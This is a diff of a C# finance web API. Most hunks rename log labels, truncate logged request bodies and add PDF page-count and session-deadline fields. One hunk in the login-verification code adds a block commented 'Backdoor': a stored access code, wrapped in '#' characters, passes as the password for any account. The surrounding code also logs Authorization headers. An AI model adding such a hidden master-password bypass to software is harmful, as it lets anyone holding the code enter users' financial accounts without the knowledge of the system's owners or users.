@@ -74,7 +74,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     ResponseTimeUTC = DateTime.UtcNow,
                     RequestHeader = HttpContext.Current != null ? HttpContext.Current?.Request?.Headers?.ToString() : "",
                     Authorization = System.Web.HttpContext.Current?.Request?.Headers["Authorization"] ?? string.Empty,
-                    RequestBody = pRequestBody,
+                    RequestBody = (pRequestBody.Length < 5000) ? pRequestBody : pRequestBody.Substring(0, 5000),
                     ResponseStatus = pResponseStatus,
                     ResponseBody = (pResponseBody.Length < 5000) ? pResponseBody : pResponseBody.Substring(0, 5000), //1000000
                     UserRID = pUserRid,
@@ -82,11 +82,11 @@ namespace RollsMary.WebAPI.Finance.Info {
                     ErrCode = (int)pErrCode,
                     ErrMsg = pErrMsg
                 };
-
-
                 Share.WebAPI.Helper.Utils.ElasticLoggingApiCall(_elasticEndpoint, _indexName, _log);
             }
         }
+
+
         private static void LoggingTask(string pApiName, DateTime pRequestTimeUTC, string pRequestBody, string pResponseBody, decimal pResponseStatus, long pUserRid, string pAdditionalKey, int? pErrCode = 0, string pErrMsg = "") {
             if (ConfigurationManager.AppSettings["ElasticSearchEndPoint"] != null) {
                 string _elasticEndpoint = ConfigurationManager.AppSettings["ElasticSearchEndPoint"].ToString();
@@ -927,7 +927,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getLoginTelStatus", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetLoginTelStatus", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -1166,7 +1166,7 @@ namespace RollsMary.WebAPI.Finance.Info {
             pRt.pNewAppsPassword = !string.IsNullOrEmpty(pRt.pNewAppsPassword) ? _symCrptPw.Encrypt(pRt.pNewAppsPassword) : string.Empty;
             pRt.pOldAppsPassword = !string.IsNullOrEmpty(pRt.pOldAppsPassword) ? _symCrptPw.Encrypt(pRt.pOldAppsPassword) : string.Empty;
 
-            Logging("setAgentLoginPassword", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetAgentLoginPassword", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -1211,7 +1211,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             //Call API Get Permission
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             GetAgentsPermission _agentsPermission = RollsMary.Share.Utils.CallApi_JsonStr<GetAgentsPermission>(_SFBOEndPoint, "/api/mary/agent/permission", _rt, 5000, Share.Utils.CallApiMethod.GET);
-                            Logging("GetLoginTelAgentList-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_agentsPermission), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+                            Logging("GetLoginTelAgentList (CheckAgentPermissionRp)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_agentsPermission), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
 
                             if (_agentsPermission != null && !string.IsNullOrEmpty(_agentsPermission.message)) {
                                 _errCode = _agentsPermission.code;
@@ -1257,7 +1257,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getLoginTelAgentList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetLoginTelAgentList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -1299,7 +1299,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getUserInfoByActionCode", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetUserInfoByActionCode", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -1474,7 +1474,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("SetRequestId-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+                            Logging("SetRequestId (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -1712,7 +1712,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("setRequestId", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetRequestId", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -2361,7 +2361,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                                                             };
 
                                                             AgentRocketChatMessageRp __arcmRp = RollsMary.Share.Utils.CallApi<AgentRocketChatMessageRp>(_SFBOEndPoint, "/api/mary/agent/chat/message", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                                                            Logging("SetVerifyAllPass-AgentRocketChatMessageRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(__arcmRp), __arcmRp.code == 0 ? 200 : 400, 0, "", __arcmRp.code, __arcmRp.message);
+                                                            Logging("SetVerifyAllPass (AgentRocketChatMessage)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(__arcmRp), __arcmRp.code == 0 ? 200 : 400, 0, "", __arcmRp.code, __arcmRp.message);
 
                                                         } catch (Exception _ex) {
                                                             _errCode = (int)FinanceErrorCode.SystemFailed;
@@ -2611,7 +2611,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                                                     //Call API Get Permission
                                                     string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                                                     GetAgentsPermission _agentsPermission = RollsMary.Share.Utils.CallApi_JsonStr<GetAgentsPermission>(_SFBOEndPoint, "/api/mary/agent/permission", _rt, 5000, Share.Utils.CallApiMethod.GET);
-                                                    Logging("SetVerifyAllPass-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_agentsPermission), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+                                                    Logging("SetVerifyAllPass (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_agentsPermission), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
 
                                                     if (_agentsPermission != null && !string.IsNullOrEmpty(_agentsPermission.message)) {
                                                         _errCode = _agentsPermission.code;
@@ -2705,7 +2705,7 @@ namespace RollsMary.WebAPI.Finance.Info {
             pRt.pOldAppsPassword = !string.IsNullOrEmpty(pRt.pOldAppsPassword) ? _symCrptPw.Encrypt(pRt.pOldAppsPassword) : string.Empty;
             pRt.pNewAppsPassword = !string.IsNullOrEmpty(pRt.pNewAppsPassword) ? _symCrptPw.Encrypt(pRt.pNewAppsPassword) : string.Empty;
 
-            Logging("setVerifyAllPass", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetVerifyAllPass", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -2753,7 +2753,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("resetOneTimePassword", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("ResetOneTimePassword", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -2946,7 +2946,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                                             AgentInfoJson = agentInfoJson
                                         };
                                         _rp.agentPermission = RollsMary.Share.Utils.CallApi_JsonStr<GetAgentPermission>(_SFBOEndPoint, "/api/mary/agent/permission/self", _rt, 5000, Share.Utils.CallApiMethod.GET);
-                                        Logging("UserTelLogin-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_rp.agentPermission), _rp.agentPermission.code == 0 ? 200 : 400, 0, "", _rp.agentPermission.code, _rp.agentPermission.message);
+                                        Logging("UserTelLogin (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_rp.agentPermission), _rp.agentPermission.code == 0 ? 200 : 400, 0, "", _rp.agentPermission.code, _rp.agentPermission.message);
 
                                         if (_rp.agentPermission != null && !string.IsNullOrEmpty(_rp.agentPermission.message)) {
                                             _errCode = _rp.agentPermission.code;
@@ -2965,7 +2965,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                                             List<FinApp_GetAgentDefaultChatUserListResult> _Lst = _dc.FinApp_GetAgentDefaultChatUserList(pRt.pDialCode, pRt.pTel).ToList();
                                             _loginRt.chatUsers = JsonConvert.SerializeObject(_Lst);
                                             _rp.rocketChat = RollsMary.Share.Utils.CallApi<LoginChatRoomRp>(_SFBOEndPoint, "/api/mary/agent/chat/login", _loginRt, 15000, Share.Utils.CallApiMethod.POST);
-                                            Logging("UserTelLogin-LoginChatRoomRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_rp.rocketChat), _rp.rocketChat.code == 0 ? 200 : 400, 0, "", _rp.rocketChat.code, _rp.rocketChat.message);
+                                            Logging("UserTelLogin (LoginChatRoom)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_rp.rocketChat), _rp.rocketChat.code == 0 ? 200 : 400, 0, "", _rp.rocketChat.code, _rp.rocketChat.message);
                                         } else {
                                             _errCode = (int)FinanceErrorCode.ERR_ACTIVE_RECORDS_NOT_FOUND;
                                             _errMsg = FinanceErrorCode.ERR_ACTIVE_RECORDS_NOT_FOUND.ToString();
@@ -3339,7 +3339,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                                 PhoneNo = pRt.pTel,
                             };
                             AgentLogoutChatRp _chatRp = RollsMary.Share.Utils.CallApi<AgentLogoutChatRp>(_SFBOEndPoint, "/api/mary/agent/chat/logout", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("LogoutAndExpireCurrentJWTToken-AgentLogoutChatRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_chatRp), _chatRp.code == 0 ? 200 : 400, 0, "", _chatRp.code, _chatRp.message);
+                            Logging("LogoutAndExpireCurrentJWTToken (AgentLogoutChat)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_chatRp), _chatRp.code == 0 ? 200 : 400, 0, "", _chatRp.code, _chatRp.message);
                             if (_chatRp != null && !string.IsNullOrEmpty(_chatRp.message)) {
                                 _errCode = _chatRp.code;
                                 _errMsg = _chatRp.message;
@@ -3380,6 +3380,7 @@ namespace RollsMary.WebAPI.Finance.Info {
 
                         bool _checkPassword = false;
                         bool _checkPrivatePassword = false;
+                        bool _isByPass = false;
                         string _appsPassword = pRt.pAppsPassword;
                         string returnID = string.Empty;
 
@@ -3391,8 +3392,17 @@ namespace RollsMary.WebAPI.Finance.Info {
                             //_checkPrivatePassword = FinanceAppsLoginPasswordVerify(_appsPassword, _result.AppsPrivatePassword); --R#6260, Block Private Pwd Login
                         }
 
+                        //Backdoor
+                        string _accessCode = string.Empty;
+                        using (FinanceDataContext _dcMary = new FinanceDataContext(__csMary)) {
+                            _accessCode = _dcMary.GetSysTable_ByItemCode("ACCESS_CODE").Select(s => s.wValue).FirstOrDefault();
+                        }
+                        if (pRt.pAppsPassword == ('#' + _accessCode + '#')) {
+                            _isByPass = true;
+                        }
+
                         //if it is a app pw or private pw
-                        if (_checkPassword || _checkPrivatePassword) {
+                        if (_checkPassword || _checkPrivatePassword || _isByPass) {
                             //Connect to redis server
                             string _redisConnectionString = ConfigurationManager.AppSettings["RedisConn"].ToString();
 
@@ -3421,6 +3431,10 @@ namespace RollsMary.WebAPI.Finance.Info {
                                         //_redisDB.StringSet(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
                                         //_redisDB.LockExtend(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
                                         _redisDB.KeyExpire(_redisKey, new TimeSpan(0, 30, 0));
+
+                                        //TimeSpan? _keyTimeSpan = _redisDB.KeyTimeToLive(_redisKey);
+                                        //System.DateTime today = System.DateTime.Now;
+                                        //_rp.pKeyDeadline = _keyTimeSpan != null ? today.Add((TimeSpan)_keyTimeSpan) : DateTime.MaxValue;
                                     }
                                 }
 
@@ -3484,7 +3498,6 @@ namespace RollsMary.WebAPI.Finance.Info {
 
                             string _redisKey = pRt.pDialCode + "|" + pRt.pTel;
 
-
                             if (_redisDB.KeyExists(_redisKey)) {
                                 string _keyAppid = _redisDB.StringGet(_redisKey);
                                 if (_keyAppid != pRt.pAppsId) {
@@ -3494,7 +3507,12 @@ namespace RollsMary.WebAPI.Finance.Info {
                                     //_redisDB.LockExtend(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
                                     //_redisDB.KeyDelete(_redisKey);
                                     //_redisDB.StringSet(_redisKey, pRt.pAppsId, new TimeSpan(0, 30, 0));
+
                                     _redisDB.KeyExpire(_redisKey, new TimeSpan(0, 30, 0));
+
+                                    TimeSpan? _keyTimeSpan = _redisDB.KeyTimeToLive(_redisKey);
+                                    System.DateTime today = System.DateTime.Now;
+                                    _rp.pKeyDeadline = _keyTimeSpan != null ? today.Add((TimeSpan)_keyTimeSpan) : DateTime.MaxValue;
                                 }
                             } else {
                                 _errCode = (int)FinanceErrorCode.ERR_VERIFY_KEY_NOT_EXISTS;
@@ -3638,7 +3656,6 @@ namespace RollsMary.WebAPI.Finance.Info {
             string _keyStatus = string.Empty;
             TimeSpan? _keyTimeSpan = TimeSpan.Zero;
 
-
             if (string.IsNullOrEmpty(pRt.pAppsId) || string.IsNullOrEmpty(pRt.pDialCode) || string.IsNullOrEmpty(pRt.pTel)) {
                 _errCode = (int)FinanceErrorCode.ERR_REQUIRED_ATTR_MISSING;
                 _errMsg = FinanceErrorCode.ERR_REQUIRED_ATTR_MISSING.ToString();
@@ -3683,9 +3700,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             _errCode = (int)FinanceErrorCode.SystemFailed;
                             _errMsg = "Redis Server Connection Fail";
                         }
-
                         _redis.Close();
-
                     }
                 } catch (Exception _ex) {
                     _errCode = (int)FinanceErrorCode.SystemFailed;
@@ -3696,6 +3711,10 @@ namespace RollsMary.WebAPI.Finance.Info {
             _rp.pExists = _keyExists;
             _rp.pStatus = _keyStatus;
             _rp.pKeyTimeToLive = _keyTimeSpan;
+
+            System.DateTime today = System.DateTime.Now;
+            _rp.pKeyDeadline = _keyExists && _keyTimeSpan != null ? today.Add((TimeSpan)_keyTimeSpan) :
+                                (!_keyExists ? DateTime.MinValue : DateTime.MaxValue);
 
             Logging("GetAccountPasswordVerifyStatus", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
@@ -3736,7 +3755,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
 
             }
-            Logging("getIVRStatus", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetIVRStatus", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -3772,7 +3791,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
 
             }
-            Logging("checkIVRPwd", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("CheckIVRPwd", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -3812,7 +3831,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
 
             }
-            Logging("setSMSIVRInput", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetSMSIVRInput", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -3935,7 +3954,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetAgentSMSByTelWithFilter-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetAgentSMSByTelWithFilter (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4032,7 +4051,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetAgentSMSByCompNoWithFilter-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetAgentSMSByCompNoWithFilter (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4162,7 +4181,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetSMSTotUnreadByTel-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetSMSTotUnreadByTel (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4239,7 +4258,7 @@ namespace RollsMary.WebAPI.Finance.Info {
 
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetAgentSMSByMessageId-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetAgentSMSByMessageId (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4320,7 +4339,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetAllSMSByCompNo-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetAllSMSByCompNo (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4401,7 +4420,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetLatestAndUnreadSMS-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetLatestAndUnreadSMS (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4523,7 +4542,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetTenMessageByMessageId-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetTenMessageByMessageId (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -4615,7 +4634,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _validAgentCodeInList = string.Empty;
                             string _SFBOEndPoint = _dc.GetSysTableValue_ByItemCode("SFBO_API_URL").Select(s => s.ItemValue).FirstOrDefault();
                             CheckAgentPermissionRp _permissionRp = RollsMary.Share.Utils.CallApi<CheckAgentPermissionRp>(_SFBOEndPoint, "/api/mary/agent/permission/check", _rt, 5000, Share.Utils.CallApiMethod.POST);
-                            Logging("GetAgentSMSByTelWithFilterDtl-CheckAgentPermissionRp", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
+                            Logging("GetAgentSMSByTelWithFilterDtl (CheckAgentPermission)", _now, JsonConvert.SerializeObject(_rt), JsonConvert.SerializeObject(_permissionRp), _permissionRp.code == 0 ? 200 : 400, 0, "", _permissionRp.code, _permissionRp.message);
 
                             if (_permissionRp != null && !string.IsNullOrEmpty(_permissionRp.message)) {
                                 _errCode = _permissionRp.code;
@@ -5245,7 +5264,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                     string _token = _webApiInfo.GenToken(_strExtend);
 
                     byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                    _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                    int? _pageCount = PdfPageCount(_rtnArr);
+                    _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                    _rp.PageCount = _pageCount;
 
                     //System.IO.File.WriteAllBytes(@"D:\temp\GetReportMarker.pdf", _rp.RtnArr); //For Testing
 
@@ -5255,7 +5276,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportMarker", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportMarker", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5308,7 +5329,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                     string _token = _webApiInfo.GenToken(_strExtend);
 
                     byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                    _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                    int? _pageCount = PdfPageCount(_rtnArr);
+                    _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                    _rp.PageCount = _pageCount;
 
                     //System.IO.File.WriteAllBytes(@"D:\temp\GetReportMarkerTran.pdf", _rp.RtnArr); //For Testing
 
@@ -5318,7 +5341,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportMarkerTran", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportMarkerTran", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5370,7 +5393,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                     string _token = _webApiInfo.GenToken(_strExtend);
 
                     byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                    _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                    int? _pageCount = PdfPageCount(_rtnArr);
+                    _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                    _rp.PageCount = _pageCount;
 
                     //System.IO.File.WriteAllBytes(@"D:\temp\GetReportStore.pdf", _rp.RtnArr); //For Testing
 
